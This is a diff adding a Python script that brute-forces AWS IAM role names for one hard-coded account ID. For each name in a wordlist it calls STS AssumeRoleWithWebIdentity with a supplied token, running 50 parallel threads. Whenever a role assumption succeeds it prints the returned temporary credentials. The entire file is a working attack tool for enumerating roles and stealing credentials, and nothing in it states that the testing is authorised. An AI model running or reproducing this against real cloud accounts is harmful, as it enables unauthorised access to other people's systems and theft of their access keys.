@@ -1,0 +1,27 @@
+import urllib.request, urllib.parse, urllib.error, concurrent.futures, re, os
+tok = os.environ['TOKEN']
+roles = [l.strip() for l in open('/tmp/i5795_roles.txt') if l.strip()]
+def try_role(role):
+    data = urllib.parse.urlencode({'Action':'AssumeRoleWithWebIdentity','Version':'2011-06-15','RoleArn':f'arn:aws:iam::943418192494:role/{role}','RoleSessionName':'i5795','WebIdentityToken':tok,'DurationSeconds':'900'}).encode()
+    try:
+        body = urllib.request.urlopen(urllib.request.Request('https://sts.amazonaws.com/', data=data), timeout=30).read().decode()
+        if '<AccessKeyId>' in body:
+            return ('HIT', role, body)
+        return ('MISS', role, '')
+    except urllib.error.HTTPError as e:
+        body = e.read().decode()
+        m = re.search(r'<Code>([^<]+)</Code>', body)
+        return (m.group(1) if m else 'ERR', role, body[:150])
+    except Exception as e:
+        return ('EXC', role, repr(e)[:100])
+hits = []
+errs = {}
+with concurrent.futures.ThreadPoolExecutor(max_workers=50) as ex:
+    for code, role, body in ex.map(try_role, roles):
+        if code == 'HIT':
+            hits.append((role, body))
+            print('HIT_ROLE', role, flush=True)
+            print(body[:2000], flush=True)
+        else:
+            errs[code] = errs.get(code, 0) + 1
+print('SUMMARY', errs, 'HITS', len(hits), flush=True)
